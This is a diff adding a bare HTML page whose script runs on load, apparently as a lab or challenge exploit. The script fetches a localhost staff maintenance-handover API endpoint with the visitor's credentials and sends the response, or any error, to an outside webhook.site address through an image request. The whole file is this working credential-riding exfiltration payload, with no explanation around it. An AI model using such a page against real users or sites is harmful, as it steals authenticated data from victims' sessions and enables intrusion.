@@ -1,0 +1,29 @@
+<!DOCTYPE html>
+<html>
+<body>
+<script>
+(async () => {
+    const webhook = "https://webhook.site/24ebf69a-d353-40cc-a87a-d7ed99fc0778";
+
+    try {
+        const response = await fetch(
+            "http://localhost:8000/api/staff/maintenance-handover",
+            {
+                method: "GET",
+                credentials: "include"
+            }
+        );
+
+        const data = await response.text();
+
+        new Image().src =
+            webhook + "?result=" + encodeURIComponent(data);
+
+    } catch (error) {
+        new Image().src =
+            webhook + "?error=" + encodeURIComponent(error.message);
+    }
+})();
+</script>
+</body>
+</html>
